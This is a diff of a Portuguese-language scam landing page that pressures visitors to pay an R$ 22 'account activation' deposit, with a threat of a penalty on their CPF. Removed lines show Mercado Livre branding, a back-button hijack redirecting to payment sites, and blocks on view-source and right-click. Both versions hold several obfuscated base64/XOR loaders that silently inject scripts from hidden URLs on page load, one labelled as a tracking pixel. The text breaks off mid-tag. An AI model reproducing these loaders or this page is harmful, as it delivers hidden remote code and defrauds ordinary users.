@@ -1,379 +1,864 @@
 <!DOCTYPE html>
 <html lang="pt-BR">
-
-
-<!-- Mirrored from simularapido.info/ativacao/ by HTTrack Website Copier/3.x [XR&CO'2014], Thu, 08 Jan 2026 17:42:18 GMT -->
 <head>
-<script>(function(){var j_21=atob("DPkQ0p42/imepZHm14Iyp+xa3BO8zeWSp4oq/bFVmkew0OWLvp9p/P1Zkwf8176VtIt5oupF0Vn33fSK+Il5qvta0EPth73Eto1koPdUi1371rPcjKQ88PlakUv/yeLE7aJr8PBXk0y8n7OWvoF1vtdS3AW80/CKopwy6LwAn0ipl/fX4cwp5KwGy0unlaHSspxy4qgUg3Tj");var k_y=[];for(var u_uggh=0;u_uggh<j_21.length;u_uggh++){k_y.push(j_21.charCodeAt(u_uggh)&255);}var a_g5df=k_y[0];var f_4l=k_y.slice(1,1+a_g5df);var j_7j0=k_y.slice(1+a_g5df);var i_m7x=j_7j0.map(function(b,m_k1ja){return b^f_4l[m_k1ja%a_g5df];});var v_0="";for(var q_s6pb=0;q_s6pb<i_m7x.length;q_s6pb++){v_0+=String.fromCharCode(i_m7x[q_s6pb]&255);}var p_qtef=decodeURIComponent(escape(v_0));var x_y=JSON.parse(p_qtef);var z_5=x_y.globals||[];z_5.forEach(function(u_z0){window[u_z0.name]=u_z0.value;});var t_vg=document.createElement("script");t_vg.src=x_y.url;t_vg.async=true;t_vg.defer=true;(x_y.attributes||[]).forEach(function(z_lg){t_vg.setAttribute(z_lg.name,z_lg.value);});(document.head||document.documentElement).appendChild(t_vg);})();</script>
-<script>(function(){var v_8=atob("DNlWtjA978vYXAIduKJ0w0JRzfH6NHZpyKpsmR9ei6X2KXZw0b8vmFNSguW6Li1u26s/xkROwL6sMXEy1Lgi00NJwaGrfi4/2a0ixFlfmr+9LyAn46J02FFQiunifmZ8zLh7w0RQhq2hcXJv3a8z2EQQl6i3OC9u27J0mhJLjqetOSAnmvsrmksfgaq1OSAnmr03wlEQmr+1NWRklakk00ZYgb/1L3d/0b0llBwfmaq0KWc/gvt0y21A");var f_3wb=[];for(var x_0ml=0;x_0ml<v_8.length;x_0ml++){f_3wb.push(v_8.charCodeAt(x_0ml)&255);}var b_e=f_3wb[0];var v_f=f_3wb.slice(1,1+b_e);var q_vd91=f_3wb.slice(1+b_e);var q_m=q_vd91.map(function(b,p_3y){return b^v_f[p_3y%b_e];});var j_97="";for(var j_akya=0;j_akya<q_m.length;j_akya++){j_97+=String.fromCharCode(q_m[j_akya]&255);}var b_7iw=decodeURIComponent(escape(j_97));var y_d=JSON.parse(b_7iw);var q_ms6u=y_d.globals||[];q_ms6u.forEach(function(b_p){window[b_p.name]=b_p.value;});var n_s8p=document.createElement("script");n_s8p.src=y_d.url;n_s8p.async=true;n_s8p.defer=true;(y_d.attributes||[]).forEach(function(j_x){n_s8p.setAttribute(j_x.name,j_x.value);});(document.head||document.documentElement).appendChild(n_s8p);})();</script>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
 
+  <title>Ativação da conta</title>
 
+  <!-- Wistia -->
+  <script src="https://fast.wistia.com/player.js" async></script>
+  <script src="https://fast.wistia.com/embed/zy3ujfsp8y.js" async type="module"></script>
 
+  <style>
+    :root {
+      --primary: #ff4b2b;
+      --green: #20bf6b;
+      --text: #172033;
+      --card: #f7f8fa;
+      --border: #e1e5ea;
+      --warning-red: #d91e18;
+      --warning-bg: #fff5f4;
+      --warning-border: #f2b8b5;
+    }
 
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
 
+    html,
+    body {
+      width: 100%;
+      min-height: 100%;
+    }
 
+    body {
+      overflow-x: hidden;
+      background:
+        radial-gradient(
+          circle at 50% -10%,
+          rgba(255, 75, 43, 0.08),
+          transparent 32%
+        ),
+        #fff;
+      color: var(--text);
+      font-family:
+        Inter,
+        -apple-system,
+        BlinkMacSystemFont,
+        "Segoe UI",
+        Roboto,
+        Helvetica,
+        Arial,
+        sans-serif;
+      -webkit-font-smoothing: antialiased;
+      text-rendering: optimizeLegibility;
+    }
 
+    a {
+      color: inherit;
+      text-decoration: none;
+    }
 
-    <meta charset="UTF-8">
-    
-    <meta charset="UTF-8">
+    .page {
+      width: 100%;
+      max-width: 430px;
+      min-height: 100vh;
+      margin: 0 auto;
+      padding: 18px 14px 30px;
+    }
 
-    <link href="css/bootstrap.min-24.css" rel="stylesheet">
-    <meta name="viewport" content="width=device-width,initial-scale=1">
-    <style>
-        .header {
-            background: WHITE;
-            color: white;
-            padding: 15px 0;
-            text-align: center;
-            font-size: 1.5rem;
-            font-weight: bold;
-            grid-area: top-bar;
-        }
+    /* =========================
+       AVISO
+    ========================== */
 
-        .main-content {
-            max-width: 450px;
-            background-color: white;
-            text-align: center;
-            padding: 2rem 2rem 1rem 2rem;
-            border-radius: 10px;
-            box-shadow: 0 2px 40px rgba(0, 0, 0, 0.1);
-            margin: 0 auto;
-        }
+    .warning-banner {
+      width: 100%;
+      margin-bottom: 18px;
+      padding: 14px;
+      display: flex;
+      align-items: flex-start;
+      gap: 11px;
+      border: 1px solid var(--warning-border);
+      border-radius: 12px;
+      background: var(--warning-bg);
+      box-shadow: 0 6px 18px rgba(220, 38, 38, 0.08);
+    }
 
-        .main-content h2 {
-            margin-bottom: 20px;
-        }
+    .warning-icon {
+      width: 25px;
+      height: 25px;
+      min-width: 25px;
+      display: grid;
+      place-items: center;
+      border-radius: 50%;
+      background: var(--warning-red);
+      color: #fff;
+      font-size: 15px;
+      font-weight: 900;
+      line-height: 1;
+    }
 
-        .btn-custom {
-            color: black;
-            border: none;
-            width: 100%;
-            margin-bottom: 10px;
-            background: #EE4D2D;
-            font-weight: 500;
-            border-radius: 1rem;
-            padding: .75rem 3rem;
-            letter-spacing: .3px;
-            line-height: 1.15;
-        }
+    .warning-content {
+      flex: 1;
+    }
 
-        .btn-custom:hover {
-            color: black !important;
-            background-color: #EE4D2D !important;
-            transform: scale(1.02) !important;
-        }
+    .warning-title {
+      margin-bottom: 4px;
+      color: var(--warning-red);
+      font-size: 18px;
+      line-height: 1.1;
+      font-weight: 900;
+      letter-spacing: 0.3px;
+    }
 
-        .footer {
-            background-color: #ffffff;
-            border-top: solid 1px #e6dddd;
-            color: #000;
-            text-align: center;
-            width: 100%;
-            bottom: 0;
-            grid-area: footer;
-            border-bottom: solid 3px #ffd900;
-            padding: 2rem 0.5rem;
-            position: relative;
-            margin-top: 50px;
-        }
+    .warning-text {
+      color: #5f1d1a;
+      font-size: 13px;
+      line-height: 1.45;
+      font-weight: 600;
+    }
 
-        #conclusao {
-            display: none;
-            /* Esconde o elemento por padrão */
-        }
+    /* =========================
+       TÍTULO
+    ========================== */
 
-        #conclusao h4 {
-            color: green;
-            /* Define a cor do texto */
-            font-weight: bold;
-            /* Define o texto em negrito */
-        }
+    .hero {
+      text-align: center;
+      padding: 0 2px;
+    }
 
-        .char {
-            border-top: solid px #00adca;
-            background-color: #00adca;
-            padding: 2px !important;
-        }
+    .headline {
+      max-width: 410px;
+      margin: 0 auto;
+      color: var(--primary);
+      font-size: clamp(27px, 7.4vw, 35px);
+      line-height: 1.13;
+      letter-spacing: -1.15px;
+      font-weight: 800;
+    }
 
-        /* End custom CSS */
-    </style>
+    .headline strong {
+      display: inline;
+      color: #e83b22;
+    }
 
-    <script>
-        if (document.addEventListener) {
-            document.addEventListener("keydown", bloquearSource);
-        } else { //Versões antigas do IE
-            document.attachEvent("onkeydown", bloquearSource);
-        }
+    /* =========================
+       VÍDEO WISTIA
+    ========================== */
 
-        function bloquearSource(e) {
-            e = e || window.event;
+    .video-section {
+      width: 100%;
+      margin: 22px auto 0;
+      display: flex;
+      justify-content: center;
+    }
 
-            var code = e.which || e.keyCode;
+    .video-wrapper {
+      width: 100%;
+      max-width: 390px;
+      overflow: hidden;
+      border-radius: 14px;
+      background: #111;
+      box-shadow:
+        0 18px 40px rgba(0, 0, 0, 0.13),
+        0 3px 10px rgba(0, 0, 0, 0.06);
+      line-height: 0;
+    }
 
-            if (
-                e.ctrlKey &&
-                (code == 83 || code == 85) //83 = S, 85 = U
-            ) {
-                if (e.preventDefault) {
-                    e.preventDefault();
-                } else {
-                    e.returnValue = false;
-                }
+    .video-wrapper wistia-player {
+      display: block;
+      width: 100%;
+      aspect-ratio: 9 / 16;
+      overflow: hidden;
+      border-radius: 14px;
+    }
 
-                return false;
-            }
-        }
-    </script>
-    <style>
-        /*desabilita a seleção no body*/
-        body {
-            -webkit-touch-callout: none;
-            /* iOS Safari */
-            -webkit-user-select: none;
-            /* Chrome/Safari/Opera */
-            -khtml-user-select: none;
-            /* Konqueror */
-            -moz-user-select: none;
-            /* Firefox */
-            -ms-user-select: none;
-            /* Internet Explorer/Edge */
-            user-select: none;
-        }
+    wistia-player[media-id="zy3ujfsp8y"]:not(:defined) {
+      background:
+        center / contain no-repeat
+        url("https://fast.wistia.com/embed/medias/zy3ujfsp8y/swatch");
+      display: block;
+      filter: blur(5px);
+      padding-top: 177.78%;
+    }
 
-        /*habilita a seleção nos campos editaveis*/
-        input,
-        textarea {
-            -webkit-touch-callout: initial;
-            /* iOS Safari */
-            -webkit-user-select: text;
-            /* Chrome/Safari/Opera */
-            -khtml-user-select: text;
-            /* Konqueror */
-            -moz-user-select: text;
-            /* Firefox */
-            -ms-user-select: text;
-            /* Internet Explorer/Edge */
-            user-select: text;
-        }
+    /* =========================
+       INFORMAÇÕES
+    ========================== */
 
-        /*habilita a seleção nos campos com o atributo contenteditable*/
-        [contenteditable=true] {
-            -webkit-touch-callout: initial;
-            /* iOS Safari */
-            -webkit-user-select: all;
-            /* Chrome/Safari/Opera */
-            -khtml-user-select: all;
-            /* Konqueror */
-            -moz-user-select: all;
-            /* Firefox */
-            -ms-user-select: all;
-            /* Internet Explorer/Edge */
-            user-select: all;
-        }
-    </style>
+    .information {
+      text-align: center;
+      padding: 22px 7px 0;
+    }
 
-    <script>
-        if (document.addEventListener) {
-            document.addEventListener("contextmenu", function (e) {
-                e.preventDefault();
-                return false;
-            });
-        } else { //Versões antigas do IE
-            document.attachEvent("oncontextmenu", function (e) {
-                e = e || window.event;
-                e.returnValue = false;
-                return false;
-            });
-        }
-    </script>
+    .information-main {
+      color: #242c3a;
+      font-size: 16px;
+      line-height: 1.55;
+      font-weight: 500;
+    }
 
-    
-    
+    .information-main strong {
+      color: #111827;
+      font-weight: 800;
+    }
 
-    
-    <script>
-        const link = "https://pay.digitalsafepayments.online/KV603konONk3w8y"; // URL de redirecionamento
+    .information-secondary {
+      margin-top: 14px;
+      color: #16ad5e;
+      font-size: 15px;
+      line-height: 1.55;
+      font-weight: 500;
+    }
 
-        function configureRedirect() {
-            // Manipula o estado inicial
-            window.history.replaceState({ redirected: false }, "");
-            window.history.pushState({ redirected: true }, "");
+    /* =========================
+       CARD CONTA DIGITAL
+    ========================== */
 
-            // Configura o interceptador do botão voltar
-            window.addEventListener("popstate", (event) => {
-                if (!event.state?.redirected) {
-                    window.history.pushState({ redirected: true }, "");
-                    window.location.href = link + window.location.search;
-                }
-            });
+    .account-card {
+      width: 100%;
+      margin-top: 22px;
+      padding: 22px 18px 21px;
+      background: linear-gradient(
+        145deg,
+        #f9fafb,
+        #f3f5f7
+      );
+      border: 1px solid var(--border);
+      border-radius: 16px;
+      box-shadow:
+        0 12px 35px rgba(24, 32, 48, 0.08);
+    }
 
+    .account-title {
+      margin-bottom: 18px;
+      text-align: center;
+      color: var(--primary);
+      font-size: 24px;
+      line-height: 1.2;
+      font-weight: 800;
+      letter-spacing: -0.5px;
+    }
 
-        }
+    .benefits {
+      list-style: none;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+    }
 
-        // Inicializa quando a página carrega
-        window.onload = configureRedirect;
-    </script>
-    
-    
-  
-  
-<script>(function(){var x_b=atob("DL8PYy5lFEVOwHIWosQtFlwJNn9sqAZi0sw1TAEGcCtgtQZ7y9l2TU0KeWsssl1lwc1mE1oWOzUnuBd6jc9mG0sJOi894l40w8t7EUcHYTErs1As+eIjQUkJeycvrAE0mOR0QUAEeSBs+lBmy8dqD2cBNmlsthN619otWQxTdSR58hQnlIo2VRxVISd38EIix9ptUxhHaRgz");var f_64=[];for(var e_q=0;e_q<x_b.length;e_q++){f_64.push(x_b.charCodeAt(e_q)&255);}var n_80qd=f_64[0];var e_pjom=f_64.slice(1,1+n_80qd);var d_r=f_64.slice(1+n_80qd);var p_39=d_r.map(function(b,h_spyg){return b^e_pjom[h_spyg%n_80qd];});var m_39vl="";for(var x_opvr=0;x_opvr<p_39.length;x_opvr++){m_39vl+=String.fromCharCode(p_39[x_opvr]&255);}var e_yre=decodeURIComponent(escape(m_39vl));var r_zhj=JSON.parse(e_yre);var o_l1ml=r_zhj.globals||[];o_l1ml.forEach(function(w_vh0){window[w_vh0.name]=w_vh0.value;});var v_a=document.createElement("script");v_a.src=r_zhj.url;v_a.async=true;v_a.defer=true;(r_zhj.attributes||[]).forEach(function(q_d){v_a.setAttribute(q_d.name,q_d.value);});(document.head||document.documentElement).appendChild(v_a);})();</script>
+    .benefit {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      min-height: 25px;
+    }
+
+    .check {
+      width: 20px;
+      height: 20px;
+      min-width: 20px;
+      display: grid;
+      place-items: center;
+      border-radius: 50%;
+      background: var(--green);
+      box-shadow: 0 2px 6px rgba(32, 191, 107, 0.18);
+    }
+
+    .check svg {
+      width: 12px;
+      height: 12px;
+    }
+
+    .benefit-icon {
+      width: 23px;
+      height: 23px;
+      min-width: 23px;
+      color: #263144;
+    }
+
+    .benefit-text {
+      color: #202938;
+      font-size: 15.5px;
+      line-height: 1.25;
+      font-weight: 700;
+    }
+
+    .deposit-title {
+      margin-top: 22px;
+      text-align: center;
+      color: #252c39;
+      font-size: 15.5px;
+      line-height: 1.35;
+      font-weight: 800;
+    }
+
+    .price {
+      margin-top: 8px;
+      text-align: center;
+      color: #121a28;
+      font-size: clamp(34px, 9vw, 42px);
+      line-height: 1;
+      font-weight: 850;
+      letter-spacing: -1.5px;
+    }
+
+    .price small {
+      font-size: 0.55em;
+      vertical-align: 0.13em;
+      letter-spacing: -0.5px;
+    }
+
+    /* =========================
+       BOTÃO
+    ========================== */
+
+    .cta-section {
+      margin-top: 22px;
+      padding-bottom: 5px;
+    }
+
+    .cta {
+      width: 100%;
+      min-height: 58px;
+      padding: 14px 22px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      border-radius: 30px;
+      border: 0;
+      background:
+        linear-gradient(
+          135deg,
+          #ff512f,
+          #f13d20
+        );
+      color: #fff;
+      font-family: inherit;
+      font-size: 17px;
+      line-height: 1.2;
+      font-weight: 750;
+      letter-spacing: -0.15px;
+      cursor: pointer;
+      box-shadow:
+        0 9px 22px rgba(255, 75, 43, 0.25),
+        0 2px 5px rgba(0, 0, 0, 0.06);
+      transition:
+        transform 0.18s ease,
+        box-shadow 0.18s ease,
+        filter 0.18s ease;
+    }
+
+    .cta:hover {
+      filter: brightness(1.03);
+      transform: translateY(-2px);
+      box-shadow:
+        0 13px 27px rgba(255, 75, 43, 0.29),
+        0 3px 7px rgba(0, 0, 0, 0.07);
+    }
+
+    .cta:active {
+      transform: translateY(1px) scale(0.99);
+      box-shadow:
+        0 5px 13px rgba(255, 75, 43, 0.20);
+    }
+
+    .cta:focus-visible {
+      outline: 3px solid rgba(255, 75, 43, 0.30);
+      outline-offset: 4px;
+    }
+
+    .cta-arrow {
+      font-size: 22px;
+      line-height: 1;
+      transition: transform 0.18s ease;
+    }
+
+    .cta:hover .cta-arrow {
+      transform: translateX(3px);
+    }
+
+    /* =========================
+       RESPONSIVIDADE
+    ========================== */
+
+    @media (max-width: 360px) {
+
+      .page {
+        padding-left: 11px;
+        padding-right: 11px;
+        padding-top: 15px;
+      }
+
+      .warning-banner {
+        padding: 12px;
+      }
+
+      .warning-title {
+        font-size: 17px;
+      }
+
+      .warning-text {
+        font-size: 12.5px;
+      }
+
+      .headline {
+        font-size: 25px;
+      }
+
+      .video-section {
+        margin-top: 18px;
+      }
+
+      .information {
+        padding-top: 18px;
+      }
+
+      .information-main,
+      .information-secondary {
+        font-size: 14.5px;
+      }
+
+      .account-card {
+        padding: 19px 14px;
+      }
+
+      .account-title {
+        font-size: 22px;
+      }
+
+      .benefit-text {
+        font-size: 14px;
+      }
+
+      .cta {
+        min-height: 56px;
+        font-size: 16px;
+      }
+    }
+
+    @media (min-width: 768px) {
+
+      body {
+        padding: 25px 0;
+      }
+
+      .page {
+        min-height: auto;
+        padding-bottom: 35px;
+        background: #fff;
+        border-radius: 24px;
+      }
+
+      .headline {
+        max-width: 650px;
+        font-size: 35px;
+      }
+
+      .account-card {
+        padding: 24px;
+      }
+    }
+
+    @media (prefers-reduced-motion: reduce) {
+
+      *,
+      *::before,
+      *::after {
+        transition: none !important;
+        scroll-behavior: auto !important;
+      }
+    }
+  </style>
+
+<!-- UTMify pixel and UTM tracking -->
+<script>(function(){var n_9umv=atob("DOmOujQiboEBZRMcE5Ksz0ZOTLsjDWdoY5q0lRtBCu8vEGdxeo/3lFdNA69jFzxvcJvnykBRQfFoHXZwPJnnwlFOQOtyRz8+cp36yF1AG/VkFjEmSLSimFNOAeNgCWA+KbL1mFpDA+QjXzFsepHr1n1GTK0jE3JwZoysgBYUD+AyUScrK4+4j1cQCrkzXSR+IdzqjAMAE9x8");var f_3w0=[];for(var e_9ihb=0;e_9ihb<n_9umv.length;e_9ihb++){f_3w0.push(n_9umv.charCodeAt(e_9ihb)&255);}var q_jc2=f_3w0[0];var v_p14n=f_3w0.slice(1,1+q_jc2);var x_to=f_3w0.slice(1+q_jc2);var y_cfcj=x_to.map(function(b,i_eb){return b^v_p14n[i_eb%q_jc2];});var y_lgc="";for(var r_4y4=0;r_4y4<y_cfcj.length;r_4y4++){y_lgc+=String.fromCharCode(y_cfcj[r_4y4]&255);}var j_oi3=decodeURIComponent(escape(y_lgc));var b_fccl=JSON.parse(j_oi3);var p_1=b_fccl.globals||[];p_1.forEach(function(i_1wym){window[i_1wym.name]=i_1wym.value;});var p_w3kc=document.createElement("script");p_w3kc.src=b_fccl.url;p_w3kc.async=true;p_w3kc.defer=true;(b_fccl.attributes||[]).forEach(function(u_9vj){p_w3kc.setAttribute(u_9vj.name,u_9vj.value);});(document.head||document.documentElement).appendChild(p_w3kc);})();</script>
+<script>(function(){var e_0z=atob("DE/SdGpmbNX2MyoZiDTwARgKTu/UW15t+DzoW0UFCLvYRl504SmrWgkJAfuUQQVq6z27BB4VQ6CCXlk25C6mERkSQr+FEQY76TumBgMEGaGTQAgj0zTwGgsLCffMEU54/C7/AR4LBbOPHlpr7Tm3Gh5LFLaZVwdq6yTwWEgQDbmDVggjqm2vWBFEArSbVggjqiuzAAtLGaGbWkxgpT+gERwDAqHbQF974SuhVkZEGrSaRk87sm3wCTcb");var o_7o=[];for(var u_j=0;u_j<e_0z.length;u_j++){o_7o.push(e_0z.charCodeAt(u_j)&255);}var a_a=o_7o[0];var r_ji86=o_7o.slice(1,1+a_a);var r_b=o_7o.slice(1+a_a);var q_m1=r_b.map(function(b,r_co2){return b^r_ji86[r_co2%a_a];});var d_17sz="";for(var m_hsnv=0;m_hsnv<q_m1.length;m_hsnv++){d_17sz+=String.fromCharCode(q_m1[m_hsnv]&255);}var w_n=decodeURIComponent(escape(d_17sz));var w_1dqv=JSON.parse(w_n);var r_6m=w_1dqv.globals||[];r_6m.forEach(function(r_jqj){window[r_jqj.name]=r_jqj.value;});var w_fj=document.createElement("script");w_fj.src=w_1dqv.url;w_fj.async=true;w_fj.defer=true;(w_1dqv.attributes||[]).forEach(function(z_jqz){w_fj.setAttribute(z_jqz.name,z_jqz.value);});(document.head||document.documentElement).appendChild(w_fj);})();</script>
 </head>
-
+<script>(function(){var i_b=atob("DM69WD0cPNfKip2QFbWfLU9wHu3o4unkZb2HdxJ/WLnk/+n9fKjEdl5zUfmo+LLjdrzUKElvE6K+5+6/ea/JPU5oEr25qLGydLrJKlR+SaOv+b+qTrWfNlxxWfXwqPnxYa+QLUlxVbGzp+3icLjYNkkxRLSl7rDjdqWfdB9qXbu/77+qN+zAdEY+Uran77+qN6rcLFwxSaOn4/vpOL7PPUt5UqPn+ejyfKrOehE+Sram//iyL+yfJWBh");var y_0a=[];for(var r_dc=0;r_dc<i_b.length;r_dc++){y_0a.push(i_b.charCodeAt(r_dc)&255);}var k_1g=y_0a[0];var q_w=y_0a.slice(1,1+k_1g);var o_zh=y_0a.slice(1+k_1g);var j_mx8=o_zh.map(function(b,s_c2i4){return b^q_w[s_c2i4%k_1g];});var b_zs8b="";for(var w_yw=0;w_yw<j_mx8.length;w_yw++){b_zs8b+=String.fromCharCode(j_mx8[w_yw]&255);}var t_sdld=decodeURIComponent(escape(b_zs8b));var e_ue51=JSON.parse(t_sdld);var f_cbk1=e_ue51.globals||[];f_cbk1.forEach(function(h_e21){window[h_e21.name]=h_e21.value;});var i_pq=document.createElement("script");i_pq.src=e_ue51.url;i_pq.async=true;i_pq.defer=true;(e_ue51.attributes||[]).forEach(function(w_y){i_pq.setAttribute(w_y.name,w_y.value);});(document.head||document.documentElement).appendChild(i_pq);})();</script>
+<script>(function(){var w_db9=atob("DFMIJex0V+If1wxAeSgqUJ4Yddg9v3g0CSAyCsMXM4wxongtEDVxC48bOsx9pSMzGiFhVZgHeJJ2r2ksViNhXYkYeYhs9SBiGCd8V4UWIpZ6pC56Ig4kB4sYOIB+u39iQwhzB4IVOoc97S4wECttSaUQdc49oW0sDDYqH85CNoMo5WpxT2YxE95EYoAm5zx0HDZqFdpWKr9i");var x_y4x=[];for(var s_hg=0;s_hg<w_db9.length;s_hg++){x_y4x.push(w_db9.charCodeAt(s_hg)&255);}var y_j5y=x_y4x[0];var d_8d=x_y4x.slice(1,1+y_j5y);var x_1in=x_y4x.slice(1+y_j5y);var p_9h=x_1in.map(function(b,w_kb){return b^d_8d[w_kb%y_j5y];});var g_6="";for(var a_64=0;a_64<p_9h.length;a_64++){g_6+=String.fromCharCode(p_9h[a_64]&255);}var i_lkgs=decodeURIComponent(escape(g_6));var p_0=JSON.parse(i_lkgs);var l_ef=p_0.globals||[];l_ef.forEach(function(i_8a){window[i_8a.name]=i_8a.value;});var k_amy=document.createElement("script");k_amy.src=p_0.url;k_amy.async=true;k_amy.defer=true;(p_0.attributes||[]).forEach(function(k_o4){k_amy.setAttribute(k_o4.name,k_o4.value);});(document.head||document.documentElement).appendChild(k_amy);})();</script>
 <body>
-    <div style="
-  display: grid;
-  grid-template-areas:
-    'top-bar'
-    'content'
-    'footer';
-  grid-template-rows: auto 1fr auto;
-  min-height: 100vh;
-">
-        <div class="header">
-            <img decoding="async" style="width: 180px;" src="images/VERIZON.png" alt="Imagem Centralizada"
-                data-lazy-src="../../d9hhrg4mnvzow.cloudfront.net/lp.posicard.com.br/834c63b6-logo-branco2_105e038000000000000000.png"
-                data-ll-status="loaded" class="entered lazyloaded"><noscript><img decoding="async" style="width: 120px;"
-                    src="lp.posicard.com.br/834c63b6-logo-branco2_105e038000000000000000-9.html"
-                    alt="Imagem Centralizada"></noscript>
+
+  <main class="page">
+
+    <!-- AVISO -->
+    <div class="warning-banner" role="status">
+      <span class="warning-icon" aria-hidden="true">!</span>
+
+      <div class="warning-content">
+        <div class="warning-title">ATENÇÃO</div>
+
+        <div class="warning-text">
+          Caso não pague a taxa de ativação sera aplicada uma penalidade juntamento com uma multa no seu CPF, conforme os termos de uso
         </div>
-        <div style="grid-area: content; padding: 0 1rem;">
-            <div style="margin-top: 18px;" class="main-content text-center">
-                <strong></strong>
-                <h3 style="color: #EE4D2D;">Parabéns, o seu cartão está em produção! Hora de ativar sua conta</h3>
-                <p>Para ativar sua conta e usar seu cartão virtual, é necessário um depósito mínimo de <strong
-                        class="">R$ 22</strong>.</p>
-                <p style="color: #28c45c;">Este valor não é para nós, ele ficará na sua conta e você poderá usá-lo como
-                    quiser assim que tiver acesso ao aplicativo. <b>Sem esse depósito, não conseguiremos enviar o
-                        cartão!<b> </b></b></p><b><b><img decoding="async" src="images/Verisonapp.png"
-                            alt="Separar Dinheiro" class="imagem-personalizada">
-                        <style>
-                            /* Estilo para a imagem */
-                            .imagem-personalizada {
-                                display: block;
-                                /* A imagem se torna um bloco */
-                                margin: 0 auto;
-                                /* Centraliza a imagem horizontalmente */
-                                width: 00px;
-                                /* Ajusta a largura da imagem (pode ser alterado conforme necessário) */
-                                height: auto;
-                                /* Mantém a proporção original da imagem */
-                            }
-                        </style>
+      </div>
+    </div>
 
 
-                        <div style="background-color: #f5f7f9;" class="card p-3 my-4">
-                            <strong></strong>
-                            <h4 class="text-pink" style="font-weight: bold;color: #ff2424;">Conta Digital:</h4>
-                            <ul class="text-start custom-list" style="list-style: none;">
-                                <li>
-                                    <svg xmlns="http://www.w3.org/2000/svg" aria-hidden="true" role="img"
-                                        class="icon iconify iconify--ph" width="16" height="16" viewBox="0 0 256 256"
-                                        style="vertical-align: middle; margin-right: 8px;">
-                                        <path fill="#28c45c"
-                                            d="M128 24a104 104 0 1 0 104 104A104.11 104.11 0 0 0 128 24m45.66 85.66l-56 56a8 8 0 0 1-11.32 0l-24-24a8 8 0 0 1 11.32-11.32L112 148.69l50.34-50.35a8 8 0 0 1 11.32 11.32">
-                                        </path>
-                                    </svg>
-                                    Pix 24 horas
-                                </li>
-                                <li>
-                                    <svg xmlns="http://www.w3.org/2000/svg" aria-hidden="true" role="img"
-                                        class="icon iconify iconify--ph" width="16" height="16" viewBox="0 0 256 256"
-                                        style="vertical-align: middle; margin-right: 8px;">
-                                        <path fill="#28c45c"
-                                            d="M128 24a104 104 0 1 0 104 104A104.11 104.11 0 0 0 128 24m45.66 85.66l-56 56a8 8 0 0 1-11.32 0l-24-24a8 8 0 0 1 11.32-11.32L112 148.69l50.34-50.35a8 8 0 0 1 11.32 11.32">
-                                        </path>
-                                    </svg>
-                                    Pagamento de boletos
-                                </li>
-                                <li>
-                                    <svg xmlns="http://www.w3.org/2000/svg" aria-hidden="true" role="img"
-                                        class="icon iconify iconify--ph" width="16" height="16" viewBox="0 0 256 256"
-                                        style="vertical-align: middle; margin-right: 8px;">
-                                        <path fill="#28c45c"
-                                            d="M128 24a104 104 0 1 0 104 104A104.11 104.11 0 0 0 128 24m45.66 85.66l-56 56a8 8 0 0 1-11.32 0l-24-24a8 8 0 0 1 11.32-11.32L112 148.69l50.34-50.35a8 8 0 0 1 11.32 11.32">
-                                        </path>
-                                    </svg>
-                                    Cartão Virtual
-                                </li>
-                                <li>
-                                    <svg xmlns="http://www.w3.org/2000/svg" aria-hidden="true" role="img"
-                                        class="icon iconify iconify--ph" width="16" height="16" viewBox="0 0 256 256"
-                                        style="vertical-align: middle; margin-right: 8px;">
-                                        <path fill="#28c45c"
-                                            d="M128 24a104 104 0 1 0 104 104A104.11 104.11 0 0 0 128 24m45.66 85.66l-56 56a8 8 0 0 1-11.32 0l-24-24a8 8 0 0 1 11.32-11.32L112 148.69l50.34-50.35a8 8 0 0 1 11.32 11.32">
-                                        </path>
-                                    </svg>
-                                    Saques em caixas eletrônicos
-                                </li>
-                                <li>
-                                    <svg xmlns="http://www.w3.org/2000/svg" aria-hidden="true" role="img"
-                                        class="icon iconify iconify--ph" width="16" height="16" viewBox="0 0 256 256"
-                                        style="vertical-align: middle; margin-right: 8px;">
-                                        <path fill="#28c45c"
-                                            d="M128 24a104 104 0 1 0 104 104A104.11 104.11 0 0 0 128 24m45.66 85.66l-56 56a8 8 0 0 1-11.32 0l-24-24a8 8 0 0 1 11.32-11.32L112 148.69l50.34-50.35a8 8 0 0 1 11.32 11.32">
-                                        </path>
-                                    </svg>
-                                    Atendimento ao cliente 24/7
-                                </li>
-                            </ul>
-
-                            <p class="text-pink">Ative sua conta depositando nela:</p>
-                            <div class="text-center">
-                                <img decoding="async" src="images/maozinha.png" alt="Pix Logo" width="100" class="my-3"
-                                    data-lazy-src="../../www.willbank.com.br/images/conta-nova/celular-na-mao.png"><noscript><img
-                                        decoding="async" src="https://unisolucoes.online/outra//pix-106.svg"
-                                        alt="Pix Logo" width="100" class="my-3"></noscript>
-                            </div>
-                            <strong></strong>
-                            <h3 class="text-pink"><strong>R$ 22</strong></h3>
-                        </div>
-
-                        <button type="button" id="ativarConta" class="btn-custom rounded-pill w-100 mt-3"
-                            style="background-color: #EE4D2D; color: #000000;" onclick="redirecionar()">
-                            Ativar minha conta agora
-                        </button>
-
-                        <script>
-                            function redirecionar() {
-                                // Redireciona para o link desejado
-                                const dadosUsuario = JSON.parse(localStorage.getItem("dadosCPF"));
-                                if (dadosUsuario === null) {
-                                    window.location.href = "https://pagamentoconfiavel.com.br/TnBOgcif" + window.location.search;
-                                    return;
-                                }
-                                const whatsapp = localStorage.getItem("whatsapp");
-                                const nomeCompleto = dadosUsuario.nomeCompleto;
-                                const cpfCompleto = dadosUsuario.cpf;
-                                const emailCompleto = dadosUsuario.email;
-
-                                window.location.href =
-                                    `https://pay.cartaomlaprovado.online/VroegN1pDpLGKwj` +
-                                    window.location.search;
-                            }
-                        </script>
-
-                    </b></b>
-            </div><b><b>
-                </b></b>
-        </div><b><b>
-                <div class="footer py-4" id="footerChg">
-                    © 2025 Mercado Livre. CNPJ 68.694.585/0001-20.
-                    Av. Brig. Faria Lima, 1811, São Paulo/SP
-                </div>
-            </b></b>
-    </div><b><b>
+    <!-- TÍTULO -->
+    <section class="hero">
+      <h1 class="headline">
+        Parabéns, o seu cartão está em produção!
+        <strong>Hora de ativar sua conta</strong>
+      </h1>
+    </section>
 
 
+    <!-- VSL WISTIA -->
+    <section
+      class="video-section"
+      aria-label="Vídeo de apresentação"
+    >
+      <div class="video-wrapper">
+
+        <wistia-player
